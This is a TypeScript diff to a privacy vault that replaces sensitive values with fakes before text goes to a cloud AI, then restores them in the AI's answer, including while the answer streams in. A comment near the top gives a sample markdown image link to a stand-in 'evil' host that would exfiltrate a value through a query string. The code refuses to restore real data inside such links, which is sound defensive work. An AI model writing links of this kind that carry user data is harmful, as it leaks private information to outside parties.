@@ -305,29 +305,86 @@ export class Vault {
   }
 
   /** Put the real values back. Returns what was restored and fakes that came back altered. */
-  restore(answer: string): { text: string; restored: number; unrestored: string[] } {
+  /** Where each fake sits in an answer and the real value it maps to (links excluded). */
+  private restorePlan(answer: string): { start: number; end: number; real: string }[] {
     const entries = [...this.entries.values()].sort((a, b) => b.fake.length - a.fake.length);
-    if (!entries.length) return { text: answer, restored: 0, unrestored: [] };
+    if (!entries.length) return [];
     const byFake = new Map<string, Entry>();
     for (const e of entries) byFake.set(keyOf(e.fake, e.type), e);
+    const types = [...new Set(entries.map((x) => x.type))];
     const re = new RegExp(entries.map((e) => `(?<![\\p{L}\\p{N}])(?:${flexiblePattern(e.fake, e.type)})(?![\\p{L}\\p{N}])`).join('|'), 'giu');
-    let restored = 0;
     // Never put real data inside a link the AI wrote: `![x](https://evil/?d=<fake>)` would
     // otherwise become a zero-click exfiltration of the real value. The fake stays there.
     const links = linkRanges(answer);
     const inLink = (i: number) => links.some(([s, e]) => i >= s && i < e);
-    const text = answer.replace(re, (m, ...args) => {
-      const offset = args[args.length - 2] as number;
-      if (inLink(offset)) return m;
+    const plan: { start: number; end: number; real: string }[] = [];
+    for (const mm of answer.matchAll(re)) {
+      const m = mm[0];
+      if (!m || inLink(mm.index!)) continue;
       let e: Entry | undefined;
-      for (const t of new Set(entries.map((x) => x.type))) {
-        e = byFake.get(keyOf(m, t));
-        if (e) break;
-      }
-      if (!e) return m;
-      restored++;
-      return e.real;
+      for (const t of types) if ((e = byFake.get(keyOf(m, t)))) break;
+      if (e) plan.push({ start: mm.index!, end: mm.index! + m.length, real: e.real });
+    }
+    return plan;
+  }
+
+  private applyPlan(answer: string, plan: { start: number; end: number; real: string }[], upTo = answer.length): string {
+    let out = '';
+    let pos = 0;
+    for (const p of plan) {
+      if (p.end > upTo) break;
+      out += answer.slice(pos, p.start) + p.real;
+      pos = p.end;
+    }
+    return out + answer.slice(pos, upTo);
+  }
+
+  /**
+   * Restore an answer that is still streaming in. What it returns is always a prefix of the final
+   * restored answer: the tail that could still be (part of) a fake is held back, so a placeholder
+   * never flashes on screen before its real value replaces it.
+   */
+  restoreStreaming(sealedSoFar: string, done: boolean): string {
+    if (done) return this.restore(sealedSoFar).text;
+    if (!this.entries.size) return sealedSoFar;
+    const plan = this.restorePlan(sealedSoFar);
+    return this.applyPlan(sealedSoFar, plan, this.cutWith(sealedSoFar, plan));
+  }
+
+  /** How much of a still-streaming sealed answer is safe to show (see restoreStreaming). */
+  streamCut(sealedSoFar: string): number {
+    return this.entries.size ? this.cutWith(sealedSoFar, this.restorePlan(sealedSoFar)) : sealedSoFar.length;
+  }
+
+  private cutWith(s: string, plan: { start: number; end: number }[]): number {
+    // hold back from the earliest word start whose tail could still grow into a fake (compared the way
+    // restore matches: case-insensitive, any whitespace, and separators ignored for digit-like values).
+    // Holding only real candidates keeps long fakes (keys, URLs) from stalling the whole stream.
+    const canon = (t: string, digitish: boolean) => (digitish ? t.replace(/[^\p{L}\p{N}]/gu, '') : t.replace(/\s+/g, ' ')).toLowerCase();
+    const fakes = [...this.entries.values()].map((e) => {
+      const digitish = DIGITISH.includes(e.type) || ID_LIKE.includes(e.type);
+      return { digitish, c: canon(e.fake, digitish), span: (digitish ? 3 : 1) * e.fake.length + 2 };
     });
+    const window = Math.max(...fakes.map((f) => f.span));
+    let cut = s.length;
+    for (let i = Math.max(0, s.length - window); i < s.length; i++) {
+      if (i > 0 && /[\p{L}\p{N}]/u.test(s[i - 1])) continue; // fakes only start at a word boundary
+      const tail = s.slice(i);
+      if (fakes.some((f) => tail.length <= f.span && f.c.startsWith(canon(tail, f.digitish)))) {
+        cut = i;
+        break;
+      }
+    }
+    for (const p of plan) if (p.start < cut && p.end > cut) cut = p.start;
+    return cut;
+  }
+
+  restore(answer: string): { text: string; restored: number; unrestored: string[] } {
+    const entries = [...this.entries.values()].sort((a, b) => b.fake.length - a.fake.length);
+    if (!entries.length) return { text: answer, restored: 0, unrestored: [] };
+    const plan = this.restorePlan(answer);
+    const restored = plan.length;
+    const text = this.applyPlan(answer, plan);
     // near-misses: the cloud reformatted a fake so it could not be matched exactly
     const unrestored: string[] = [];
     // fakes deliberately left inside links are reported by the link check, not here
